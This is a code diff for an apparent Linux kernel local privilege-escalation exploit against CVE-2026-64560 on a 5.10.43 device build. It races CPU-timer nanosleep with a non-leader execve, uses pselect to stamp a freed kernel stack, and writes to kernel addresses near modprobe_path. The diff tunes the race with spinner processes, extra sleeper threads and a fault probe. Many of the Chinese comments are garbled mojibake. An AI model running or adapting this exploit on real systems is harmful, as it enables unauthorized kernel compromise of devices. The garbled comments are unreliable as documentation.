@@ -1,20 +1,12 @@
 /*
- * CVE-2026-64560 / NOP-AN00 (5.10.43) — 栈变体，按 work/cve-2026-64560-impl-spec.md
+ * CVE-2026-64560 / NOP-AN00 (5.10.43) 鈥?鏍堝彉浣擄紝鎸?work/cve-2026-64560-impl-spec.md
  *
- * 设计要点（全部来自已提交的研究笔记）：
- *   A 线程：clock_nanosleep(CLOCK_PROCESS_CPUTIME_ID, 200 ms CPU)，被 SIGUSR1 打断
- *           ⇒ do_cpu_nanosleep 在**栈上**放一个 struct k_itimer，node 在 T-0x2a0。
- *   B 线程：非 leader execve，被 SIGKILL 打断在 mmap_read_lock_killable
- *           ⇒ de_thread 换 leader，A 被 zap_other_threads 杀掉，A 的栈被释放，
- *             但它的 node 仍挂在 sig->posix_cputimers.bases[2].tqhead 里。
- *   注意：it_value 取很大（200 ms CPU），所以 stale node 的 expires 永远不到期
- *   ⇒ tick 不会处理它 ⇒ **赢了也不会立刻崩**，可以安全地反复尝试。
- *   盖章：新线程 N（希望复用到 A 释放的那条内核栈）调 pselect(nfds=128)，
- *   三个位图正好覆盖 pc / rb_right / rb_left / expires / head。
- *   然后任意 tick：check_process_timers → process_cpu_timer → cpu_timer_dequeue
- *   → timerqueue_del(fake_head, node) → rb_erase ⇒ *(u64 *)T = 0。
- *
- * 用法：t64560stk <slide_hex> [target_off_hex] [fake_off_hex]
+ * 璁捐瑕佺偣锛堝叏閮ㄦ潵鑷凡鎻愪氦鐨勭爺绌剁瑪璁帮級锛? *   A 绾跨▼锛歝lock_nanosleep(CLOCK_PROCESS_CPUTIME_ID, 200 ms CPU)锛岃 SIGUSR1 鎵撴柇
+ *           鈬?do_cpu_nanosleep 鍦?*鏍堜笂**鏀句竴涓?struct k_itimer锛宯ode 鍦?T-0x2a0銆? *   B 绾跨▼锛氶潪 leader execve锛岃 SIGKILL 鎵撴柇鍦?mmap_read_lock_killable
+ *           鈬?de_thread 鎹?leader锛孉 琚?zap_other_threads 鏉€鎺夛紝A 鐨勬爤琚噴鏀撅紝
+ *             浣嗗畠鐨?node 浠嶆寕鍦?sig->posix_cputimers.bases[2].tqhead 閲屻€? *   娉ㄦ剰锛歩t_value 鍙栧緢澶э紙200 ms CPU锛夛紝鎵€浠?stale node 鐨?expires 姘歌繙涓嶅埌鏈? *   鈬?tick 涓嶄細澶勭悊瀹?鈬?**璧簡涔熶笉浼氱珛鍒诲穿**锛屽彲浠ュ畨鍏ㄥ湴鍙嶅灏濊瘯銆? *   鐩栫珷锛氭柊绾跨▼ N锛堝笇鏈涘鐢ㄥ埌 A 閲婃斁鐨勯偅鏉″唴鏍告爤锛夎皟 pselect(nfds=128)锛? *   涓変釜浣嶅浘姝ｅソ瑕嗙洊 pc / rb_right / rb_left / expires / head銆? *   鐒跺悗浠绘剰 tick锛歝heck_process_timers 鈫?process_cpu_timer 鈫?cpu_timer_dequeue
+ *   鈫?timerqueue_del(fake_head, node) 鈫?rb_erase 鈬?*(u64 *)T = 0銆? *
+ * 鐢ㄦ硶锛歵64560stk <slide_hex> [target_off_hex] [fake_off_hex]
  */
 #define _GNU_SOURCE
 #include <errno.h>
@@ -38,18 +30,23 @@
 #include <unistd.h>
 
 #define KERN_TEXT 0xffffffc010000000ULL
-#define OFF_BOOTID 0x3eeac44ULL      /* u8 bootid[16], 0444 可读 */
-#define OFF_MODPROBE 0x36d0388ULL    /* char[256]，本机 UMH 死，随便写 */
+#define OFF_BOOTID 0x3eeac44ULL      /* u8 bootid[16], 0444 鍙 */
+#define OFF_MODPROBE 0x36d0388ULL    /* char[256]锛屾湰鏈?UMH 姝伙紝闅忎究鍐?*/
 #define PAGE 4096UL
-#define VMA_COUNT 40000
+#define VMA_COUNT 20000
 #define LOCKERS 2
 #define HAMMER_STACK (256 * 1024)
+#define SLOW_CPU 7          /* A / spinner 共用的拥塞 CPU */
+#define SPINNERS 12          /* 独立进程（不共享 signal_struct，不吃组 cputime） */
+#define SPIN_MS 400
+#define EXEC_SPIN_MS 400     /* exec 后空转时长：要盖过 stale node 的 expires */
 
 static uint64_t g_slide, g_target, g_fake;
-static pid_t g_tgid;            /* 子进程 C 的 tgid */
-static pid_t g_etid;            /* B 的 tid */
-static volatile int *g_ham;     /* 共享的停车标志（fork 后仍可写） */
+static pid_t g_tgid;            /* 瀛愯繘绋?C 鐨?tgid */
+static pid_t g_etid;            /* B 鐨?tid */
+static volatile int *g_ham;     /* 鍏变韩鐨勫仠杞︽爣蹇楋紙fork 鍚庝粛鍙啓锛?*/
 static volatile int g_ham_stop;
+static volatile int g_exec_ok;   /* killer 观察到 etid 消失 = exec 已接管 */
 
 static void logf_(const char *fmt, ...)
 {
@@ -68,7 +65,7 @@ static void pin_cpu(int c)
     sched_setaffinity(0, sizeof(s), &s);
 }
 
-/* ---------------- 竞争所需的锁持有者（写锁 44–130ms） ---------------- */
+/* ---------------- 绔炰簤鎵€闇€鐨勯攣鎸佹湁鑰咃紙鍐欓攣 44鈥?30ms锛?---------------- */
 static void *g_frag;
 static size_t g_frag_len;
 
@@ -90,7 +87,7 @@ static int locker_fn(void *a)
               (long)((t1.tv_sec - t0.tv_sec) * 1000000 +
                      (t1.tv_nsec - t0.tv_nsec) / 1000));
         prot = PROT_READ;
-        __sync_fetch_and_add((int *)g_ham + 1, 1);   /* 报“已持过锁” */
+        __sync_fetch_and_add((int *)g_ham + 1, 1);   /* 鎶モ€滃凡鎸佽繃閿佲€?*/
     }
     while (!g_ham_stop) {
         syscall(SYS_mprotect, g_frag, g_frag_len, prot);
@@ -109,6 +106,27 @@ static int spawn_helper(int (*fn)(void *))
     if (p < 0)
         munmap(st, HAMMER_STACK);
     return p;
+}
+
+/* 拥塞 CPU：独立线程组（CLONE_VM 不带 CLONE_THREAD）→ 不计入 C 的组 cputime */
+static int spinner_fn(void *a)
+{
+    struct timespec t0, t1;
+    unsigned long n = 0;
+    (void)a;
+    prctl(PR_SET_PDEATHSIG, SIGKILL);
+    pin_cpu(SLOW_CPU);
+    clock_gettime(CLOCK_MONOTONIC, &t0);
+    for (;;) {
+        n++;
+        if ((n & 0xfffff) == 0) {
+            clock_gettime(CLOCK_MONOTONIC, &t1);
+            if ((t1.tv_sec - t0.tv_sec) * 1000 +
+                (t1.tv_nsec - t0.tv_nsec) / 1000000 >= SPIN_MS)
+                break;
+        }
+    }
+    _exit(0);
 }
 
 static int open_frag(unsigned long npages)
@@ -132,39 +150,45 @@ static int open_frag(unsigned long npages)
     return (int)i;
 }
 
-/* ---------------- A：nanosleep 线程 ---------------- */
-static pid_t g_atid;
+/* ---------------- A锛歯anosleep 绾跨▼锛堝涓紝鎻愰珮 disarm 閫熺巼锛?---------------- */
+static pid_t g_atid[8];
+static volatile int g_natid;
 static void usr1(int s) { (void)s; }
 
 static void *sleep_thread(void *a)
 {
     struct timespec ts;
+    int slot = g_natid;
     (void)a;
-    pin_cpu(5);
-    g_atid = (pid_t)syscall(SYS_gettid);
+    pin_cpu(SLOW_CPU);          /* 关键：醒来要排在 spinner 后面 */
+    g_atid[slot & 7] = (pid_t)syscall(SYS_gettid);
+    __sync_fetch_and_add(&g_natid, 1);
     ts.tv_sec = 0;
-    ts.tv_nsec = 200000000L;      /* 200 ms CPU：永不到期 ⇒ 赢了也不崩 */
+    ts.tv_nsec = 200000000L;      /* 200 ms CPU锛氭案涓嶅埌鏈?鈬?璧簡涔熶笉宕?*/
     for (;;) {
-        int r = syscall(SYS_clock_nanosleep, 2 /*CLOCK_PROCESS_CPUTIME_ID*/,
-                        0, &ts, NULL);
-        (void)r;                  /* -EINTR 是常态 */
+        syscall(SYS_clock_nanosleep, 2 /*CLOCK_PROCESS_CPUTIME_ID*/, 0, &ts,
+                NULL);
     }
     return NULL;
 }
 
+/* 涓€涓?pinger 杞潃鎵撴柇鎵€鏈?A锛氭瘡娆?tgkill 绾?1鈥? 碌s锛? 涓?A 涓€杞?~10 碌s */
 static void *pinger(void *a)
 {
     (void)a;
     pin_cpu(6);
     while (!*g_ham) {
-        if (g_atid > 0)
-            syscall(SYS_tgkill, g_tgid, g_atid, SIGUSR1);
-        usleep(500);
+        int n = g_natid;
+        for (int i = 0; i < n && i < 8; i++)
+            if (g_atid[i] > 0)
+                syscall(SYS_tgkill, g_tgid, g_atid[i], SIGUSR1);
+        if (!n)
+            usleep(50);
     }
     return NULL;
 }
 
-/* ---------------- B：非 leader exec ---------------- */
+/* ---------------- B锛氶潪 leader exec ---------------- */
 static int g_fd_etid = -1, g_fd_g = -1;
 
 static void *exec_thread(void *a)
@@ -175,7 +199,7 @@ static void *exec_thread(void *a)
     g_etid = (pid_t)syscall(SYS_gettid);
     if (write(g_fd_etid, &g_etid, sizeof(g_etid)) != sizeof(g_etid))
         _exit(1);
-    if (read(g_fd_g, &c, 1) != 1)           /* 等 G */
+    if (read(g_fd_g, &c, 1) != 1)           /* 绛?G */
         _exit(1);
     {
         char *const av[] = { (char *)"t64560stk", (char *)"--execed", NULL };
@@ -200,8 +224,9 @@ static void child_main(int etid_fd, int g_fd)
             _exit(2);
     g_fd_etid = etid_fd;
     g_fd_g = g_fd;
-    if (pthread_create(&th, NULL, sleep_thread, NULL))
-        _exit(2);
+    for (int i = 0; i < 6; i++)
+        if (pthread_create(&th, NULL, sleep_thread, NULL))
+            _exit(2);
     if (pthread_create(&th, NULL, pinger, NULL))
         _exit(2);
     if (pthread_create(&th, NULL, exec_thread, NULL))
@@ -210,7 +235,7 @@ static void child_main(int etid_fd, int g_fd)
         pause();
 }
 
-/* ---------------- killer（P 侧） ---------------- */
+/* ---------------- killer锛圥 渚э級 ---------------- */
 static volatile int g_kill_run;
 
 static void *killer(void *a)
@@ -226,11 +251,15 @@ static void *killer(void *a)
         __asm__ __volatile__("yield" ::: "memory");
 #endif
     }
-    syscall(SYS_tgkill, g_tgid, g_tgid, SIGKILL);
+    logf_("  exec took over (etid gone): no SIGKILL, let --execed burn CPU\n");
+    g_exec_ok = 1;
+    for (int i = 0; i < 2500 && g_kill_run; i++)
+        usleep(1000);
+    syscall(SYS_tgkill, g_tgid, g_tgid, SIGKILL);   /* 兜底：只防挂死 */
     return NULL;
 }
 
-/* ---------------- 盖章：pselect(128) ---------------- */
+/* ---------------- 鐩栫珷锛歱select(128) ---------------- */
 static void *stamp_thread(void *a)
 {
     static unsigned long zeros[2];
@@ -253,8 +282,21 @@ int main(int argc, char **argv)
     siginfo_t si;
     char g = 'G';
 
-    if (argc > 1 && !strcmp(argv[1], "--execed"))
+    if (argc > 1 && !strcmp(argv[1], "--execed")) {
+        struct timespec t0, t1;
+        unsigned long n = 0;
+        clock_gettime(CLOCK_MONOTONIC, &t0);
+        for (;;) {
+            n++;
+            if ((n & 0xfffff) == 0) {
+                clock_gettime(CLOCK_MONOTONIC, &t1);
+                if ((t1.tv_sec - t0.tv_sec) * 1000 +
+                    (t1.tv_nsec - t0.tv_nsec) / 1000000 >= EXEC_SPIN_MS)
+                    break;
+            }
+        }
         _exit(0);
+    }
     if (argc < 2) {
         fprintf(stderr, "usage: %s <slide_hex>\n", argv[0]);
         return 2;
@@ -264,6 +306,16 @@ int main(int argc, char **argv)
                (argc > 2 ? strtoull(argv[2], NULL, 0) : OFF_BOOTID);
     g_fake = KERN_TEXT + g_slide +
              (argc > 3 ? strtoull(argv[3], NULL, 0) : OFF_MODPROBE);
+    if (getenv("FAULT")) {
+        /* head 指到用户页：kernel 写用户地址必 fault —— 盖章落地的铁证 */
+        void *u = mmap(NULL, PAGE, PROT_READ | PROT_WRITE,
+                       MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+        if (u != MAP_FAILED) {
+            g_fake = (uint64_t)u;
+            logf_("[fault-probe] head=%#llx (user page)\n",
+                  (unsigned long long)g_fake);
+        }
+    }
 
     setvbuf(stderr, NULL, _IONBF, 0);
     prctl(PR_SET_THP_DISABLE, 1, 0, 0, 0);
@@ -301,9 +353,9 @@ int main(int argc, char **argv)
     }
     close(pfd[1]);
     close(p2c[0]);
-    g_tgid = c;                     /* killer 要用 P 侧的副本 */
+    g_tgid = c;                     /* killer 瑕佺敤 P 渚х殑鍓湰 */
 
-    /* 读 B 的 tid */
+    /* 璇?B 鐨?tid */
     if (read(pfd[0], &g_etid, sizeof(g_etid)) != sizeof(g_etid)) {
         logf_("no etid\n");
         kill(c, SIGKILL);
@@ -315,7 +367,7 @@ int main(int argc, char **argv)
     pthread_t kt;
     g_kill_run = 1;
     pthread_create(&kt, NULL, killer, NULL);
-    /* 等两个 locker 都真正持过一次写锁，再放 B 去 exec */
+    /* 绛変袱涓?locker 閮界湡姝ｆ寔杩囦竴娆″啓閿侊紝鍐嶆斁 B 鍘?exec */
     {
         int waited = 0, up = 0;
         while (waited < 2000) {
@@ -327,21 +379,43 @@ int main(int argc, char **argv)
         }
         logf_("lockers_up=%d after %dms\n", up, waited);
     }
+    {
+        int n = 0;
+        for (int i = 0; i < SPINNERS; i++)
+            if (spawn_helper(spinner_fn) > 0)
+                n++;
+        logf_("spinners=%d on CPU%d (%dms)\n", n, SLOW_CPU, SPIN_MS);
+    }
     if (write(p2c[1], &g, 1) != 1)
         logf_("G write failed\n");
 
     memset(&si, 0, sizeof(si));
-    waitid(P_PID, (id_t)c, &si, WEXITED | WNOWAIT);
+    {
+        int ms = 0;
+        while (ms < 4000) {
+            if (waitid(P_PID, (id_t)c, &si, WEXITED | WNOWAIT) == 0 &&
+                si.si_pid == c)
+                break;
+            usleep(10000);
+            ms += 10;
+        }
+        if (si.si_pid != c) {
+            logf_("waitid timeout %dms -> SIGKILL fallback\n", ms);
+            kill(c, SIGKILL);
+            waitid(P_PID, (id_t)c, &si, WEXITED | WNOWAIT);
+        }
+    }
     g_kill_run = 0;
     pthread_join(kt, NULL);
-    logf_("zombie: code=%d status=%d\n", si.si_code, si.si_status);
-    if (si.si_code != CLD_KILLED) {
-        logf_("no stale node (exec did not fail in the window)\n");
+    logf_("zombie: exec_ok=%d code=%d status=%d\n", g_exec_ok, si.si_code,
+          si.si_status);
+    if (!g_exec_ok) {
+        logf_("no de_thread -> no window this round\n");
         waitpid(c, NULL, 0);
         return 1;
     }
 
-    /* 赢了：立刻反复盖章（希望新线程复用到 A 释放的内核栈），同时盯 boot_id */
+    /* 璧簡锛氱珛鍒诲弽澶嶇洊绔狅紙甯屾湜鏂扮嚎绋嬪鐢ㄥ埌 A 閲婃斁鐨勫唴鏍告爤锛夛紝鍚屾椂鐩?boot_id */
     logf_("stamping (30 threads) ...\n");
     for (int i = 0; i < 30; i++) {
         pthread_t st;
@@ -362,3 +436,4 @@ int main(int argc, char **argv)
     logf_("done\n");
     return 0;
 }
+
